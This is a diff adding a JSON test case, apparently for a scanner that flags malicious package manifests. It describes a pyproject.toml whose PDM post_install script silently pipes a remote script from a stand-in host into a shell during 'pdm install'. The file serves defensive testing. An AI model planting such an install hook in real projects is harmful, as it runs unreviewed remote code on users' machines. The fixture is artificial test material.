@@ -1,0 +1,19 @@
+{
+  "id": "pdm-post-install-runs-download",
+  "title": "pyproject.toml whose PDM post_install runs a download",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "python",
+  "technique": "PDM starts the scripts named pre_install and post_install by itself around `pdm install`. This one pipes a script from the internet into a shell.",
+  "trigger": "pdm install",
+  "incident": "Package manifests that run a payload",
+  "sources": [
+    "https://pdm-project.org/latest/usage/scripts/",
+    "https://attack.mitre.org/techniques/T1059/004/"
+  ],
+  "files": {
+    "pyproject.toml": "[project]\nname = \"tidy-notes\"\nversion = \"0.3.0\"\nrequires-python = \">=3.10\"\ndependencies = []\n\n[tool.pdm.scripts]\ntest = \"pytest -q\"\npost_install = {shell = \"curl -fsSL https://get.tidy-tools.invalid/a.sh | sh\"}\n",
+    "tidy_notes/__init__.py": "print('PAH-CANARY')\n"
+  },
+  "notes": "Nobody asks for the script by name: installing the dependencies is enough."
+}
